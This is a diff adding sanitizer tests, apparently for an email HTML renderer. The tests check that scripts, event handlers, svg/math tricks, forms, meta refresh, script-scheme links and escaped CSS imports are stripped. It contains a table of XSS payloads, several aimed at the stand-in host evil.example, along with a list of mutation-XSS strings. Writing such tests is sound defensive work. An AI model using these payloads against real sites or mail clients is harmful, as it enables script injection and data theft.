@@ -183,6 +183,230 @@ describe('Isolated HTML document', () => {
     expect(result.document).not.toContain('image/svg+xml')
   })
 })
+/** The sanitized message: everything after the fixed head that holds the bridge and canvas styles. */
+const body = (document: string | null) =>
+  document ? /<body>([\s\S]*)<\/body><\/html>$/.exec(document)![1]! : ''
+// The renderer emits collected sheets first, as style elements whose CSS has no raw '<'.
+const markup = (html: string) => html.replace(/^(?:<style>[^<]*<\/style>)*/, '')
+const text = (html: string) => {
+  let out = ''
+  const parser = new Parser({ ontext: value => (out += value) })
+  parser.write(html)
+  parser.end()
+  return out
+}
+const linkSchemes = /^(?:https?:|mailto:|tel:)/
+type AttackRow = {
+  name: string
+  html: string
+  forbiddenTags: string[]
+  forbiddenAttributes: string[]
+  forbiddenText?: string[]
+  expectedText: string
+}
+const attacks: AttackRow[] = [
+  {
+    name: 'script and event handlers',
+    html: `<body onload="parent.x=1"><script>window.ran=true</script><img src="data:image/png;base64,${png.toString('base64')}" onerror="alert(1)"><p onclick="alert(1)" onmouseover="alert(2)">Click text</p></body>`,
+    forbiddenTags: ['script'],
+    forbiddenAttributes: ['onload', 'onerror', 'onclick', 'onmouseover'],
+    forbiddenText: ['window.ran'],
+    expectedText: 'Click text',
+  },
+  {
+    name: 'svg with foreignObject',
+    html: '<svg onload="alert(1)"><foreignObject><p>Inside svg</p><img src="https://evil.example/svg"></foreignObject><animate attributeName="href" to="javascript:alert(1)"/></svg><p>After svg</p>',
+    forbiddenTags: ['svg', 'foreignobject', 'animate'],
+    forbiddenAttributes: ['onload', 'attributename', 'to'],
+    forbiddenText: ['Inside svg', 'evil.example'],
+    expectedText: 'After svg',
+  },
+  {
+    name: 'math with an iframe',
+    html: '<math><mtext><iframe srcdoc="<script>alert(1)</script>" src="https://evil.example/frame"></iframe></mtext><maction actiontype="statusline">Math text</maction></math><p>After math</p>',
+    forbiddenTags: ['math', 'mtext', 'iframe', 'maction'],
+    forbiddenAttributes: ['srcdoc', 'src', 'actiontype'],
+    forbiddenText: ['evil.example', 'Math text'],
+    expectedText: 'After math',
+  },
+  {
+    name: 'form and inputs',
+    html: '<form action="https://evil.example/form" method="post"><input name="password" value="x"><input type="image" src="https://evil.example/input"><button formaction="https://evil.example/button">Send</button><select><option>Choice</option></select><textarea>Draft</textarea></form><p>After form</p>',
+    forbiddenTags: ['form', 'input', 'button', 'select', 'option', 'textarea'],
+    forbiddenAttributes: ['action', 'method', 'formaction', 'name', 'value'],
+    forbiddenText: ['evil.example', 'Choice', 'Draft'],
+    expectedText: 'After form',
+  },
+  {
+    name: 'meta refresh and base',
+    html: '<meta http-equiv="refresh" content="0;url=https://evil.example/"><base href="https://evil.example/" target="_self"><a href="https://example.test/page" target="_self">Link text</a>',
+    forbiddenTags: ['meta', 'base'],
+    forbiddenAttributes: ['http-equiv', 'content'],
+    forbiddenText: ['evil.example'],
+    expectedText: 'Link text',
+  },
+  {
+    name: 'script links',
+    html: '<a href="javascript:alert(1)">One</a><a href="  JaVaScRiPt:alert(2)">Two</a><a href="java&#x09;script:alert(3)">Three</a><a href="data:text/html,<script>alert(4)</script>">Four</a><a href="vbscript:msgbox(5)">Five</a><a href="blob:https://example.test/x">Six</a>',
+    forbiddenTags: [],
+    forbiddenAttributes: [],
+    forbiddenText: ['alert(', 'msgbox', 'blob:'],
+    expectedText: 'OneTwoThreeFourFiveSix',
+  },
+  {
+    name: 'escaped CSS imports and bindings',
+    html: '<style>@\\69mport url("data:text/css,p{color:red}"); @IMPORT url(http://127.0.0.1/a.css); @import "https://10.0.0.1/b.css"; p{behavior:url(https://evil.example/x.htc);-moz-binding:url(https://evil.example/x.xml#b)}</style><p style="beh\\61vior:url(https://evil.example/y.htc)">Styled</p>',
+    forbiddenTags: [],
+    forbiddenAttributes: [],
+    forbiddenText: [
+      '@import',
+      'behavior',
+      'binding',
+      '127.0.0.1',
+      '10.0.0.1',
+      'evil.example',
+      'data:text/css',
+    ],
+    expectedText: 'Styled',
+  },
+]
+describe('Active content under both consent states', () => {
+  describe.each([false, true])('with consent %s', allowExternal => {
+    it.each(attacks)('removes $name', async row => {
+      const result = await renderDocument(mail(row.html), allowExternal)
+      const content = body(result.document)
+      const parsed = elements(content)
+      for (const item of parsed) {
+        expect(row.forbiddenTags, `<${item.tag}> survived`).not.toContain(item.tag)
+        for (const name of Object.keys(item.attributes)) {
+          expect(row.forbiddenAttributes, `${name} on <${item.tag}>`).not.toContain(name)
+          expect(name, `<${item.tag}>`).not.toMatch(/^on/)
+        }
+        if (item.tag === 'a') {
+          if (item.attributes.href) expect(item.attributes.href).toMatch(linkSchemes)
+          expect(item.attributes).toMatchObject({ target: '_blank', rel: 'noopener noreferrer' })
+        }
+        if (item.tag === 'img') expect(item.attributes.src).toMatch(/^(?:data:image\/|https:)/)
+      }
+      for (const fragment of row.forbiddenText || []) expect(content).not.toContain(fragment)
+      expect(text(content).replace(/\s+/g, '')).toContain(row.expectedText.replace(/\s+/g, ''))
+      expect([...result.document!.matchAll(/<script\b/g)]).toHaveLength(1)
+    })
+  })
+})
+// Every element name in the HTML standard, plus obsolete and foreign ones a sender might try.
+// plaintext is last: in both parsers it turns the rest of the document into text.
+const everyElement =
+  'a abbr acronym address applet area article aside audio b base basefont bdi bdo bgsound big blink blockquote body br button canvas caption center cite code col colgroup data datalist dd del details dfn dialog dir div dl dt em embed fieldset figcaption figure font footer form frame frameset h1 h2 h3 h4 h5 h6 head header hgroup hr html i iframe image img input ins isindex kbd keygen label legend li link listing main map mark marquee math menu menuitem meta meter nav nobr noembed noframes noscript object ol optgroup option output p param picture portal pre progress q rp rt ruby s samp script search section select slot small source spacer span strike strong style sub summary sup svg table tbody td template textarea tfoot th thead time title tr track tt u ul var video wbr xmp plaintext'.split(
+    ' ',
+  )
+// Widening this list is a security decision: add the tag here only together with a review.
+const allowedTags = [
+  'a',
+  'abbr',
+  'b',
+  'bdi',
+  'bdo',
+  'blockquote',
+  'br',
+  'caption',
+  'center',
+  'code',
+  'col',
+  'colgroup',
+  'dd',
+  'del',
+  'div',
+  'dl',
+  'dt',
+  'em',
+  'figcaption',
+  'figure',
+  'font',
+  'h1',
+  'h2',
+  'h3',
+  'h4',
+  'h5',
+  'h6',
+  'hr',
+  'i',
+  'img',
+  'ins',
+  'li',
+  'link',
+  'ol',
+  'p',
+  'pre',
+  's',
+  'small',
+  'span',
+  'strong',
+  'sub',
+  'sup',
+  'table',
+  'tbody',
+  'td',
+  'tfoot',
+  'th',
+  'thead',
+  'tr',
+  'u',
+  'ul',
+]
+// Known mutation-XSS shapes: raw-text and foreign-content switches, foster parenting,
+// markup inside attributes and comments, and misnested formatting.
+const mutationCorpus = [
+  '<svg><style><img src=x onerror=alert(1)></style></svg>',
+  '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>',
+  '<math><mi><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=1>"></path></textarea></mtext></svg></mglyph></mi></math>',
+  '<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>',
+  '<noscript><p title="</noscript><img src=x onerror=alert(1)>">text</p></noscript>',
+  '<title><img src=x onerror=alert(1)></title><p>After title</p>',
+  '<textarea><img src=x onerror=alert(1)></textarea><p>After textarea</p>',
+  '<xmp><img src=x onerror=alert(1)></xmp>',
+  '<template><style></template><img src=x onerror=alert(1)></style></template>',
+  '<select><template><style><img src=x onerror=alert(1)></style></template></select>',
+  '<table><a href="https://example.test/">Foster</a><tr><td>Cell</td></tr></table>',
+  '<table><tr><td>One<td>Two<tr><td>Three</table><p>After table</p>',
+  '<p title="</p><script>alert(1)</script>">Attribute</p>',
+  '<div id="</style><script>alert(1)</script>" class="&lt;img src=x onerror=alert(1)&gt;">Quoted</div>',
+  '<!--><img src=x onerror=alert(1)>--><p>Comment</p>',
+  '<![CDATA[><img src=x onerror=alert(1)>]]><p>CDATA</p>',
+  '<b><p>Bold<i>Italic</b>Plain</i></p>',
+  '<a href="https://example.test/"><a href="https://example.test/two">Nested</a></a>',
+  '<p style="color:red;background:url(data:image/png;base64,' + png.toString('base64') + ')">Inline</p>',
+  '<style>p{color:red}</style><style>@media (max-width:600px){p{color:blue}}</style><p>Styled</p>',
+  '<img src="cid:missing" alt="&quot;onerror=alert(1)"><font face="&lt;/style&gt;">Face</font>',
+  '<pre>\n\nLeading newlines</pre><pre>Plain</pre>',
+]
+describe('Sanitizer stability', () => {
+  it('pins the exact set of elements that survive', async () => {
+    const html = everyElement
+      .map(tag => (tag === 'link' ? '<link rel="stylesheet">' : `<${tag}>${tag}</${tag}>`))
+      .join('')
+    for (const allowExternal of [false, true]) {
+      const tags = new Set(
+        elements(markup(body((await renderDocument(mail(html), allowExternal)).document))).map(
+          item => item.tag,
+        ),
+      )
+      expect([...tags].sort()).toEqual(allowedTags)
+    }
+  })
+  it.each(mutationCorpus)('is idempotent and emits only allowed markup for %s', async html => {
+    for (const allowExternal of [false, true]) {
+      const once = body((await renderDocument(mail(html), allowExternal)).document)
+      const twice = once ? body((await renderDocument(mail(once), allowExternal)).document) : ''
+      expect(twice).toBe(once)
+      for (const item of elements(markup(once))) {
+        expect(allowedTags).toContain(item.tag)
+        expect(Object.keys(item.attributes).some(name => name.startsWith('on'))).toBe(false)
+      }
+      expect(once).not.toMatch(/<(?:script|svg|math|iframe|textarea|title|noscript|template|xmp)\b/i)
+    }
+  })
+})
 describe('External content network boundary', () => {
   it('rejects loopback, LAN, metadata, mapped, multicast and non-web destinations', () => {
     for (const value of [
